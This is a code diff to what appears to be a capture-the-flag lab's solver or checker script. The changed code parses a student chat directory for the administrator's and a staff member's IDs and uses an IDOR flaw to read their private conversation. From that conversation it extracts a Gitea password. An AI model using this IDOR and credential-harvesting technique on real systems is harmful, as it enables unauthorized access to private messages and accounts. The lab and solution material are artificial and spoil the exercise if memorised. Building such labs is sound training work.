@@ -107,12 +107,49 @@ def discover_portal() -> str:
     return "http://portal.guardian." + DOMAIN
 
 
-def discover_gitea_host(student: requests.Session) -> str:
-    chat = student.get(
+def discover_staff_chat_ids(student: requests.Session) -> tuple[str, str]:
+    directory = student.get(PORTAL + "/student/chat.php", timeout=15)
+    check(directory.status_code == 200 and "Directory" in directory.text,
+          "player opens the authenticated student contact directory")
+    contacts = {}
+    pattern = re.compile(
+        r'<li>\\s*<span>\\s*<strong>(.*?)</strong>\\s*'
+        r'<small>(.*?)</small>\\s*</span>\\s*<a href="([^"]+)"',
+        re.IGNORECASE | re.DOTALL,
+    )
+    for full_name, identity, href in pattern.findall(directory.text):
+        values = parse_qs(urlsplit(html.unescape(href)).query)
+        own_ids = values.get("chat_users[0]", [])
+        contact_ids = values.get("chat_users[1]", [])
+        if len(own_ids) != 1 or len(contact_ids) != 1:
+            continue
+        username = identity.split("·", 1)[0].strip().lower()
+        if full_name.strip().lower() == "guardian administrator" or username == "admin":
+            contacts["admin"] = contact_ids[0]
+        if full_name.strip().lower() == "jamil enockson" or username == "jamil.enockson":
+            contacts["jamil"] = contact_ids[0]
+    admin_id, jamil_id = contacts.get("admin"), contacts.get("jamil")
+    check(bool(admin_id and jamil_id and admin_id != jamil_id),
+          "contact directory identifies the administrator and Jamil by visible names")
+    check(admin_id.isdigit() and jamil_id.isdigit(),
+          "staff conversation IDs are extracted from directory links, not assumed")
+    return admin_id, jamil_id
+
+
+def read_staff_conversation(student: requests.Session) -> requests.Response:
+    admin_id, jamil_id = discover_staff_chat_ids(student)
+    response = student.get(
         PORTAL + "/student/chat.php",
-        params={"chat_users[0]": "1", "chat_users[1]": "2"},
+        params={"chat_users[0]": admin_id, "chat_users[1]": jamil_id},
         timeout=15,
     )
+    check(response.status_code == 200 and FLAGS["chat_idor"] in response.text,
+          "player reads the administrator-to-Jamil conversation using discovered contact IDs")
+    return response
+
+
+def discover_gitea_host(student: requests.Session) -> str:
+    chat = read_staff_conversation(student)
     check(
         chat.status_code == 200 and "password for Gitea:" in chat.text,
         "private chat identifies Gitea as the next internal service",
@@ -158,10 +195,7 @@ def recover_gitea_password(student: requests.Session) -> str:
         params={"chat_users[0]": "1", "chat_users[1]": "2"},
         timeout=15,
     )
-    check(
-        chat.status_code == 200 and FLAGS["chat_idor"] in chat.text,
-        "player retrieves the exact Chat IDOR Flag",
-    )
+
     match = re.search(r"password for Gitea:\s*([^<\s]+)", chat.text, re.IGNORECASE)
     check(match is not None, "chat IDOR discloses the staff Gitea credential")
     return match.group(1)
